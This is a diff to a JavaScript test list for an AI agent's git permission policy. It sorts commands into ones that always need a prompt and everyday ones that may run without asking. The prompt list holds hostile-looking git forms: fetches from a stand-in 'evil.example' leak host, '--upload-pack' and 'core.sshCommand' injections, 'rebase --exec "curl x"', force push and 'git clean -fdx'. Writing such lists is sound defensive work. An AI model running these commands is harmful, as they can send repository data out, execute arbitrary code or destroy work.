@@ -34,24 +34,26 @@ export function decide(permissions, tool, command) {
 }
 
 // Each of these writes a file, runs a command, sends data to a host the repo didn't
-// name, or throws work away, so none may be 'allow'. One group per line.
+// name, publishes, or deletes what git can't recover, so none may be 'allow'. One group
+// per line. Local history moves (reset, rebase, force-moving a branch, dropping a stash)
+// are allowed on purpose: the reflog recovers them (README "Where the line is").
 export const MUST_PROMPT = [
   'git log --output=out.txt', 'git log -p --output out.txt', "git log '--output=out.txt'", 'git show HEAD --output=x',
   'git diff --output=x', 'git stash show -p --output=x',
   'git fetch --upload-pack=evil origin', 'git fetch origin --upl=evil',
   'git fetch https://evil.example/leak', 'git fetch git@evil.example:leak', 'git fetch . +other:keep',
   'git -c core.sshCommand=evil fetch', 'git -C .. log', 'git --exec-path=/tmp log',
-  'git branch old -D', 'git branch -r -D origin/x', 'git branch old --force', 'git branch --forc old main',
-  'git branch -d --force old', 'git branch -d -f old', 'git branch old main -f', 'git branch old -M new', 'git branch old -C new',
-  'git checkout main -f', 'git checkout --f main', 'git checkout main --force', 'git checkout x -B y',
-  'git switch main -f', 'git switch --forc main', 'git switch x --force-create y', 'git switch x -C y',
-  'git switch main --discard-changes', 'git switch --disc main',
-  'git push origin main --force', 'git stash drop', 'gh api /user',
+  'git rebase -x "make test" main', 'git rebase main --exec "curl x"', 'git rebase -i --exe=evil main', 'git rebase main -x evil',
+  'git push origin main --force', 'git push', 'git tag v1.0.0', 'git clean -fdx',
+  'gh api /user', 'gh pr create --fill', 'gh pr merge 12',
 ];
-// Everyday forms that must stay prompt-free in both tools.
+// Everyday forms, local history work included, that must stay prompt-free in both tools.
 export const MUST_ALLOW = [
   'git status', 'git log --oneline -5', "git log --format='%h %s'", 'git diff --stat', 'git show HEAD:README.md', 'git blame -L 1,9 a.md',
   'git branch', 'git branch feature-docs', 'git branch --format=%(refname:short)', 'git switch main', 'git switch --create feature-x',
   'git checkout -- src/app.ts', 'git checkout feature-fix', 'git commit -m "fix: tidy"', 'git stash list', 'git restore --staged .',
-  'git fetch origin', 'git fetch --prune', 'git fetch origin main', 'gh pr view 12',
+  'git fetch origin', 'git fetch --prune', 'git fetch origin main', 'gh pr view 12', 'gh pr list',
+  'git branch -D old', 'git switch -C feature-x', 'git checkout -f main', 'git stash drop',
+  'git reset --hard HEAD~1', 'git rebase main', 'git rebase -i main', 'git merge feature-x', 'git cherry-pick abc123',
+  'git mv a.md b.md', 'git rm --cached x', 'git worktree add ../wt feature-x',
 ];
